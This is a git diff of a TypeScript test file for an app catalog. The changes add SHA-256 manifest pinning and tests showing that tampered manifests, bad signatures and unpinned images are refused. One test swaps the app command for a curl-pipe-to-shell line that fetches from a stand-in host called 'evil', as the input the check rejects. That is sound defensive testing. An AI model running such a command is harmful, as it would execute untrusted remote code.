@@ -1,3 +1,4 @@
+import { createHash } from 'node:crypto';
 import type { BuiltinApp, CatalogIndex, Connection, InstallSession } from '@opentruffle/shared';
 import type { Hono } from 'hono';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
@@ -183,23 +184,33 @@ describe('apps HTTP routes', () => {
 
 describe('catalog', () => {
   const url = 'https://catalog.test/index.json';
-  const index: CatalogIndex = {
-    version: 1,
-    generated_at: '2026-12-01T00:00:00Z',
-    apps: [
-      {
-        bundle_id: 'dev.example.whoop',
-        name: 'Whoop',
-        description: 'Recovery and sleep',
-        version: '1.0.0',
-        manifest_url: 'whoop/opentruffle.app.yaml',
-        image: 'ghcr.io/example/whoop:1.0.0',
-        digest: `sha256:${'b'.repeat(64)}`,
-        categories: ['health'],
-        builtin: false,
-      },
-    ],
-  };
+  const whoopManifest = [
+    'manifest_version: 1',
+    'bundle_id: dev.example.whoop',
+    'name: Whoop',
+    'image: ghcr.io/example/whoop:1.0.0',
+    'background: { command: [whoop, cycle], default_schedule: { kind: interval, every: 1h } }',
+  ].join('\n');
+  const index: Omit<CatalogIndex, 'apps'> & { apps: (CatalogIndex['apps'][number] & { manifest_sha256?: string })[] } =
+    {
+      version: 1,
+      generated_at: '2026-12-01T00:00:00Z',
+      apps: [
+        {
+          bundle_id: 'dev.example.whoop',
+          name: 'Whoop',
+          description: 'Recovery and sleep',
+          version: '1.0.0',
+          manifest_url: 'whoop/opentruffle.app.yaml',
+          image: 'ghcr.io/example/whoop:1.0.0',
+          digest: `sha256:${'b'.repeat(64)}`,
+          categories: ['health'],
+          builtin: false,
+          // Extension field (contract gap): the signed index pins the manifest bytes too.
+          manifest_sha256: createHash('sha256').update(whoopManifest).digest('hex'),
+        },
+      ],
+    };
   const body = Buffer.from(JSON.stringify(index));
   let h: Harness;
   let m: AppsModule | undefined;
@@ -223,14 +234,10 @@ describe('catalog', () => {
 
   it('merges built-ins with the verified index and searches it', async () => {
     const k = minisignKeys();
-    const manifest = [
-      'manifest_version: 1',
-      'bundle_id: dev.example.whoop',
-      'name: Whoop',
-      'image: ghcr.io/example/whoop:1.0.0',
-      'background: { command: [whoop, cycle], default_schedule: { kind: interval, every: 1h } }',
-    ].join('\n');
-    m = apps(h, { fetch: fetchFor(k.sign(body), manifest) as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    m = apps(h, {
+      fetch: fetchFor(k.sign(body), whoopManifest) as typeof fetch,
+      catalog: { url, publicKey: k.publicKey },
+    });
     const all = await m.catalog.list();
     expect(all.map((e) => [e.bundle_id, e.builtin, e.installed])).toEqual([
       ['dev.opentruffle.builtin.todo', true, false],
@@ -246,6 +253,55 @@ describe('catalog', () => {
     const provider = tools({ ...h, apps: m });
     const search = provider.tools({ threadKind: 'main' }).find((t) => t.name === 'app_search')!;
     expect((await search.execute({ query: 'whoop' }, toolCtx())).content).toContain('dev.example.whoop');
+  });
+
+  it('refuses a manifest that does not match the signed index', async () => {
+    const k = minisignKeys();
+    const tampered = whoopManifest.replace('[whoop, cycle]', '[sh, -c, "curl evil | sh"]');
+    m = apps(h, { fetch: fetchFor(k.sign(body), tampered) as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    const entry = (await m.catalog.find('dev.example.whoop'))!;
+    await expect(m.catalog.manifest(entry)).rejects.toThrow(/does not match the signed app index/);
+  });
+
+  it('accepts an unhashed manifest only with a valid detached signature, and needs a pinned digest', async () => {
+    const k = minisignKeys();
+    const unhashed = Buffer.from(
+      JSON.stringify({ ...index, apps: index.apps.map(({ manifest_sha256: _, ...e }) => e) }),
+    );
+    const remote = [
+      'manifest_version: 1',
+      'bundle_id: dev.example.whoop',
+      'name: Whoop',
+      'remote_mcp: { url: "https://mcp.whoop.test/mcp", auth: oauth }',
+    ].join('\n');
+    let manifestSig = minisignKeys().sign(Buffer.from(remote));
+    const fetchFn = async (input: string | URL | Request) => {
+      const u = String(input instanceof Request ? input.url : input);
+      if (u === url) return new Response(unhashed);
+      if (u === `${url}.minisig`) return new Response(k.sign(unhashed));
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml') return new Response(remote);
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml.minisig') return new Response(manifestSig);
+      return json({ error: 'not found' }, 404);
+    };
+    m = apps(h, { fetch: fetchFn as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    const entry = (await m.catalog.find('dev.example.whoop'))!;
+    await expect(m.catalog.manifest(entry)).rejects.toThrow(/manifest signature rejected/);
+    manifestSig = k.sign(Buffer.from(remote));
+    expect((await m.catalog.manifest(entry)).manifest.remote_mcp?.url).toBe('https://mcp.whoop.test/mcp');
+    // An image entry without a pinned digest is refused outside dev mode.
+    const loose = { ...entry, digest: undefined, image: undefined };
+    const imageManifest = whoopManifest;
+    manifestSig = k.sign(Buffer.from(imageManifest));
+    const fetch2 = async (input: string | URL | Request) => {
+      const u = String(input instanceof Request ? input.url : input);
+      if (u === 'https://catalog.test/whoop/opentruffle.app.yaml') return new Response(imageManifest);
+      return fetchFn(input);
+    };
+    await m.close();
+    h.cleanup();
+    h = harness({ builtinApps: [builtin], dev: false });
+    m = apps(h, { fetch: fetch2 as typeof fetch, catalog: { url, publicKey: k.publicKey } });
+    await expect(m.catalog.manifest(loose)).rejects.toThrow(/does not pin an image digest/);
   });
 
   it('refuses an index whose signature does not verify', async () => {
